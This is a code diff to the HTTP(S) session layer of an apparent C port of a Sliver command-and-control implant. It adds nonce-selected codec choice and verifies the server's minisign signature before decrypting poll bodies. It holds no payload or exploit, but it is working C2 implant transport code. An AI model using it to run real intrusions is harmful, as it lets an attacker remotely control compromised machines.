@@ -1,4 +1,4 @@
-﻿/* src/transport/http_session.c - Sliver HTTP(S) C2 session layer (H3).
+/* src/transport/http_session.c - Sliver HTTP(S) C2 session layer (H3).
  *
  * The real listener does not accept bare envelopes: it authenticates a session
  * cookie, decodes the body with a nonce-selected encoder and decrypts it with the
@@ -9,11 +9,13 @@
  *              -> remember Set-Cookie (name is random per response, see
  *                 server/c2/http.go getCookieName)
  *   send     : POST encode(cipher(envelope))      -> 202 Accepted
- *   recv     : GET  (cookie) -> 200 decode(cipher(body)) | 204 idle | 403 stale
+ *   recv     : GET  (cookie) -> 200 verify(sig) + decode(cipher(body)) | 204 idle
+ *                                                                    | 403 stale
  *   close    : drop the cookie
  *
- * We always pick a nonce that is a multiple of 65537, so the server selects
- * NoEncoder (EncoderFromNonce id 0) and the encoder step is the identity.
+ * The request nonce carries the selected codec (EncoderFromNonce: id = nonce %
+ * 65537), so no in-band negotiation is needed: both sides derive it from the
+ * same id in the injected configuration.
  */
 #include "sliver/http_session.h"
 
@@ -31,11 +33,45 @@
 
 #define HTTP_SESSION_RECV_TIMEOUT_MS 15000
 
-/* Encoder used for every request/response of a session. NOP keeps the payload as
- * raw bytes; switching to BASE64/HEX only requires the listener (or the offline
- * stub) to select the same id, which sliver_encoder_pick_nonce guarantees. */
-#define SLIVER_HTTP_SESSION_ENCODER SLIVER_ENCODER_NOP
+/* Encoder used for every request/response of a session.
+ *
+ * The ids are per-database, so the build embeds them (config.encoders) and
+ * sliver_encoder_pick_nonce() emits a nonce congruent to the chosen codec's id.
+ * That is what keeps the listener decoding with the same codec we encode with.
+ *
+ * SLIVER_HTTP_SESSION_ENCODER pins one codec at build time (-1 = choose at run
+ * time); the offline encoder regression drives it via -DSLIVER_HTTP_ENCODER.
+ * The run-time order is base64 -> hex -> base32 -> nop: the first codec this
+ * build carries an id for, with NOP (the identity transform) as the last resort. */
+#ifndef SLIVER_HTTP_SESSION_ENCODER
+#define SLIVER_HTTP_SESSION_ENCODER -1
+#endif
 #define HTTP_SESSION_MAX_RESPONSE (8u * 1024u * 1024u)
+
+/* Resolves the codec for a new session (see the macro comment above). */
+static sliver_encoder_kind_t session_pick_encoder(void) {
+#if SLIVER_HTTP_SESSION_ENCODER >= 0
+  const sliver_encoder_kind_t pinned = (sliver_encoder_kind_t)SLIVER_HTTP_SESSION_ENCODER;
+  unsigned long long nonce = 0;
+  if (pinned != SLIVER_ENCODER_NOP && sliver_encoder_pick_nonce(pinned, &nonce) != 0) {
+    LOG_WARN("http-c2: encoder %s has no id in this build, using nop",
+             sliver_encoder_kind_name(pinned));
+    return SLIVER_ENCODER_NOP;
+  }
+  return pinned;
+#else
+  static const sliver_encoder_kind_t order[] = {SLIVER_ENCODER_BASE64, SLIVER_ENCODER_HEX,
+                                                SLIVER_ENCODER_BASE32};
+  size_t i;
+  for (i = 0; i < sizeof(order) / sizeof(order[0]); ++i) {
+    unsigned long long nonce = 0;
+    if (sliver_encoder_pick_nonce(order[i], &nonce) == 0) {
+      return order[i];
+    }
+  }
+  return SLIVER_ENCODER_NOP;
+#endif
+}
 
 int sliver_http_session_init(sliver_http_session_t *s, const char *host, uint16_t port,
                              int use_tls, const char *base_path) {
@@ -48,7 +84,8 @@ int sliver_http_session_init(sliver_http_session_t *s, const char *host, uint16_
   s->use_tls = use_tls;
   (void)snprintf(s->base_path, sizeof(s->base_path), "%s",
                  base_path != NULL && base_path[0] != '\0' ? base_path : "/");
-  s->enc = SLIVER_HTTP_SESSION_ENCODER;
+  s->enc = session_pick_encoder();
+  LOG_DEBUG("http-c2: session encoder %s", sliver_encoder_kind_name(s->enc));
   s->poll_timeout_ns = sliver_config_poll_timeout_ns();
   if (s->poll_timeout_ns <= 0) {
     /* Default so an idle poll does not spin: the listener answers 204 at once
@@ -62,11 +99,11 @@ int sliver_http_session_init(sliver_http_session_t *s, const char *host, uint16_
 /* --- minimal HTTP exchange ---------------------------------------------- */
 /* The listener derives the encoder from a nonce carried in the URL
  * (server/c2/http.go getNoncesFromURL: query values or path segments that parse
- * as uint64). Without one it answers 404 with ErrMissingNonce. We always emit a
- * nonce that is a multiple of 65537 so EncoderFromNonce selects id 0
- * (NoEncoder), and use a one-character query key because the authenticated
- * lookup matches keys whose length equals ImplantConfig.NonceQueryLength (1 in
- * the default profile). */
+ * as uint64). Without one it answers 404 with ErrMissingNonce. We emit a nonce
+ * congruent to the session's codec id (sliver_encoder_pick_nonce), which is 0 for
+ * NOP so the server selects NoEncoder, and use a one-character query key because
+ * the authenticated lookup matches keys whose length equals
+ * ImplantConfig.NonceQueryLength (1 in the default profile). */
 static void session_target(sliver_http_session_t *s, char *out, size_t cap) {
   sliver_http_c2_t prof;
   const char *chars = "abcdefghijklmnopqrstuvwxyz";
@@ -439,6 +476,9 @@ int sliver_http_session_recv(sliver_http_session_t *s, sliver_buf_t *env_out) {
   {
     unsigned char *decoded = NULL;
     size_t decoded_len = 0;
+    const char *pubkey;
+    size_t min_signed = SLIVER_MINISIGN_RAW_SIG_LEN + SLIVER_CHACHAPOLY_NONCE_LEN +
+                        SLIVER_CHACHAPOLY_TAG_LEN;
     if (sliver_encoder_decode(s->enc, resp, resp_len, &decoded, &decoded_len) !=
         0) {
       LOG_WARN("http-c2: poll body failed to decode");
@@ -446,25 +486,39 @@ int sliver_http_session_recv(sliver_http_session_t *s, sliver_buf_t *env_out) {
       return -1;
     }
     free(resp);
-    rc = sliver_cipher_decrypt(s->key, decoded, decoded_len, &env_out->data, &env_out->len);
+    /* Downstream bodies are [74B minisign raw signature][nonce12||AEAD], because
+     * the server's CipherContext.Encrypt signs what it just encrypted
+     * (server/cryptography: Encrypt -> append(rawSig, ciphertext)). The Go
+     * implant refuses a body shorter than the signature or one whose signature
+     * does not verify (implant CipherContext.Decrypt), so mirror that instead of
+     * skipping the header: an unverified body is exactly what a MITM would send.
+     *
+     * Upstream is the opposite: the server's Decrypt takes the nonce from byte 0
+     * and does NOT strip a signature, so send() must keep posting the bare
+     * nonce||AEAD. */
+    if (decoded_len < min_signed) {
+      LOG_WARN("http-c2: poll body too short for a signed envelope (%u bytes)",
+               (unsigned)decoded_len);
+      free(decoded);
+      return -1;
+    }
+    pubkey = sliver_config_secret(SLIVER_SECRET_MINISIGN_SERVER_PUBLIC_KEY);
+    if (pubkey == NULL || pubkey[0] == '\0') {
+      LOG_WARN("http-c2: no server minisign public key injected, refusing the body");
+      free(decoded);
+      return -1;
+    }
+    if (sliver_minisign_raw_verify(pubkey, decoded, decoded + SLIVER_MINISIGN_RAW_SIG_LEN,
+                                   decoded_len - SLIVER_MINISIGN_RAW_SIG_LEN) != 0) {
+      LOG_WARN("http-c2: poll body signature invalid (%u bytes)", (unsigned)decoded_len);
+      free(decoded);
+      return -1;
+    }
+    rc = sliver_cipher_decrypt(s->key, decoded + SLIVER_MINISIGN_RAW_SIG_LEN,
+                               decoded_len - SLIVER_MINISIGN_RAW_SIG_LEN, &env_out->data,
+                               &env_out->len);
     if (rc != 0) {
-      /* Server payloads look like cryptography.CipherContext.Decrypt inputs: a
-       * 74 byte minisign header followed by nonce||AEAD (that function strips
-       * exactly 74 bytes before decrypting). Retry past the signature. */
-      const size_t k_sig_len = 74;
-      if (decoded_len > k_sig_len + 12 + 16) {
-        rc = sliver_cipher_decrypt(s->key, decoded + k_sig_len, decoded_len - k_sig_len,
-                                   &env_out->data, &env_out->len);
-        if (rc == 0) {
-          LOG_DEBUG("http-c2: poll body decrypted after skipping the %u byte signature",
-                    (unsigned)k_sig_len);
-        } else {
-          LOG_WARN("http-c2: poll body failed to decrypt (%u bytes, also after the signature)",
-                   (unsigned)decoded_len);
-        }
-      } else {
-        LOG_WARN("http-c2: poll body failed to decrypt (%u bytes)", (unsigned)decoded_len);
-      }
+      LOG_WARN("http-c2: poll body failed to decrypt (%u bytes)", (unsigned)decoded_len);
     }
     free(decoded);
     return rc == 0 ? 0 : -1;
